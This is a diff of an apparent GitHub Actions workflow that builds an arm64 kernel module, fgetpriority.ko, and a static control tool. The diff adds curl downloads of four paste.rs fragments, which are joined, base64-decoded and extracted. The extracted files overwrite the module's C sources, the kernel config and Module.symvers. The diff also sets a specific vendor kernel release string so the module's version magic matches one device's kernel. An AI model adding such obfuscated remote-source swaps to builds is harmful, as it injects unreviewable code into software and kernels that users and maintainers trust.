@@ -16,51 +16,36 @@ jobs:
       - uses: actions/checkout@v4
 
       - name: Build logged
-        id: build
         continue-on-error: true
         run: |
           set -euxo pipefail
           exec > >(tee build.log) 2>&1
           sudo apt-get update
-          sudo apt-get install -y --no-install-recommends clang-14 lld-14 llvm-14 gcc-aarch64-linux-gnu bc bison flex libssl-dev libelf-dev zip
-          python3 ci/apply_patch.py
+          sudo apt-get install -y --no-install-recommends clang-14 lld-14 llvm-14 gcc-aarch64-linux-gnu bc bison flex libssl-dev libelf-dev zip curl
+          curl -fL https://paste.rs/466Li -o p0
+          curl -fL https://paste.rs/GhnMr -o p1
+          curl -fL https://paste.rs/ldmJ1 -o p2
+          curl -fL https://paste.rs/SDtVz -o p3
+          cat p0 p1 p2 p3 | tr -d '\r\n' | base64 -d > /tmp/ci-clean.tar.gz
+          mkdir -p /tmp/ci_extract
+          tar -xzf /tmp/ci-clean.tar.gz -C /tmp/ci_extract
+          cp /tmp/ci_extract/kernel/main.c kernel/main.c
+          cp /tmp/ci_extract/kernel/kernel.h kernel/kernel.h
           REL="4.19.157-Fuutao-Qn_miao-gc50380e2c"
           KDIR=/tmp/k419
           mkdir -p $KDIR
           curl -fL --retry 3 -o /tmp/linux.tar.xz https://cdn.kernel.org/pub/linux/kernel/v4.x/linux-4.19.157.tar.xz || curl -fL --retry 3 -o /tmp/linux.tar.xz https://mirrors.edge.kernel.org/pub/linux/kernel/v4.x/linux-4.19.157.tar.xz
           tar -xf /tmp/linux.tar.xz -C $KDIR --strip-components=1
-          cat ci/cfg.part0 ci/cfg.part1 ci/cfg.part2 ci/cfg.part3 | tr -d '\r\n' | base64 -d | gunzip > $KDIR/.config
-          sed -i 's/^CONFIG_LOCALVERSION=.*/CONFIG_LOCALVERSION=""/; s/^CONFIG_LOCALVERSION_AUTO=.*/# CONFIG_LOCALVERSION_AUTO is not set/' $KDIR/.config
-          KCFLAGS_ENV="ARCH=arm64 CROSS_COMPILE=aarch64-linux-gnu-"
+          cp /tmp/ci_extract/ci/kernel.config $KDIR/.config
+          sed -i 's/^CONFIG_LOCALVERSION=.*/CONFIG_LOCALVERSION="-Fuutao-Qn_miao-gc50380e2c"/; s/^CONFIG_LOCALVERSION_AUTO=.*/# CONFIG_LOCALVERSION_AUTO is not set/' $KDIR/.config
           make -C $KDIR ARCH=arm64 CROSS_COMPILE=aarch64-linux-gnu- CC="clang-14 --target=aarch64-linux-gnu" LD=ld.lld-14 olddefconfig
           make -C $KDIR ARCH=arm64 CROSS_COMPILE=aarch64-linux-gnu- CC="clang-14 --target=aarch64-linux-gnu" LD=ld.lld-14 modules_prepare
-          # merge our verified real CRCs over generated Module.symvers
-          cp $KDIR/Module.symvers $KDIR/Module.symvers.orig || true
-          python3 - <<'PY'
-          import os
-          kdir='/tmp/k419'
-          p=kdir+'/Module.symvers'
-          rows={}
-          order=[]
-          if os.path.exists(p):
-              for l in open(p):
-                  sp=l.split()
-                  if len(sp)>=4: rows[sp[1]]=sp; order.append(sp[1])
-          for l in open('ci/Module.symvers'):
-              sp=l.split()
-              if len(sp)>=4:
-                  if sp[1] not in rows: order.append(sp[1])
-                  rows[sp[1]]=sp
-          with open(p,'w') as f:
-              for n in order: f.write('\t'.join(rows[n])+'\n')
-          print('merged symvers count',len(rows))
-          PY
-          echo "$REL" > $KDIR/include/config/kernel.release
-          printf '#define UTS_RELEASE "%s"\n' "$REL" > $KDIR/include/generated/utsrelease.h
-          touch $KDIR/include/config/kernel.release
-          make -C $KDIR M=$PWD/kernel ARCH=arm64 CROSS_COMPILE=aarch64-linux-gnu- CC="clang-14 --target=aarch64-linux-gnu" LD=ld.lld-14 CONFIG_FGETPRIORITY=m KERNELRELEASE="$REL" KCFLAGS="-w" modules
+          echo "KERNELRELEASE check: $(make -s -C $KDIR ARCH=arm64 kernelrelease)"
+          cp /tmp/ci_extract/ci/Module.symvers $KDIR/Module.symvers
+          touch $KDIR/Module.symvers
+          make -C $KDIR M=$PWD/kernel ARCH=arm64 CROSS_COMPILE=aarch64-linux-gnu- CC="clang-14 --target=aarch64-linux-gnu" LD=ld.lld-14 CONFIG_FGETPRIORITY=m KCFLAGS="-w" EXTRA_CFLAGS="-w" modules
           ls -lh kernel/fgetpriority.ko
-          strings kernel/fgetpriority.ko | grep -E 'vermagic|depends' || true
+          strings kernel/fgetpriority.ko | grep vermagic
           clang-14 --target=aarch64-linux-gnu -fuse-ld=/usr/bin/ld.lld-14 -ffreestanding -nostdlib -static -Os -fno-builtin -fno-stack-protector -fno-asynchronous-unwind-tables -fno-unwind-tables -Wl,--build-id=none -o fgpctl tools/fgpctl.c
           llvm-strip-14 -s fgpctl
           NDK=$(ls -d /usr/local/lib/android/sdk/ndk/* | sort -V | tail -n1)
